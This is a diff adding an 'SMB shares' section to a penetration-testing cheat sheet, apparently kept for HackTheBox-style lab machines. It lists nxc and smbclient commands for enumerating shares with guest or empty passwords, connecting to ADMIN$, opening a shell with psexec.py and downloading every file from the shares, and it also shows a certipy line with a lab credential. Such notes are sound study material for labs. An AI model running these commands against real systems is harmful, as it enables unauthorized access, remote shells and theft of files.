@@ -185,3 +185,32 @@ certipy template -u 'ca_svc@sequel.htb' -p 'ClemClem123*' -template DunderMiffli
 # Now exploit ESC1, ESC2, ESC3 or ESC4
 
 ```
+
+## SMB shares
+```
+### Enumerate
+nxc smb 10.129.45.78 -u 'Administrator' -p '' --shares
+nxc smb 10.129.45.78 -u 'Guest' -p '' --shares
+smbclient -L 10.129.45.78 -U Administrator
+smbclient -L 10.129.45.78 -N
+
+### Connect
+# Connect to share
+smbclient /10.129.45.78/ADMIN$ -U Administrator
+# Shell
+psexec.py Administrator@10.129.45.78
+
+### Enumerate/download files
+# List/download all files of all shares
+nxc smb <target> -u 'Guest' -p '' -M spider_plus
+nxc smb <target> -u 'Guest' -p '' -M spider_plus -o DOWNLOAD_FLAG=True
+# Get a specific file
+nxc smb 172.16.251.152 -u user -p pass --get-file \\<target>\\ShareName\\filename.ext /tmp/whoami.txt
+nxc smb <target> -u "Guest" -p '' --get-file '\\file.txt' /tmp/file.txt --share <share>
+
+# Connect then use commands
+smbclient /10.129.45.78/ADMIN$ -U Administrator
+> dir 
+> get
+
+```
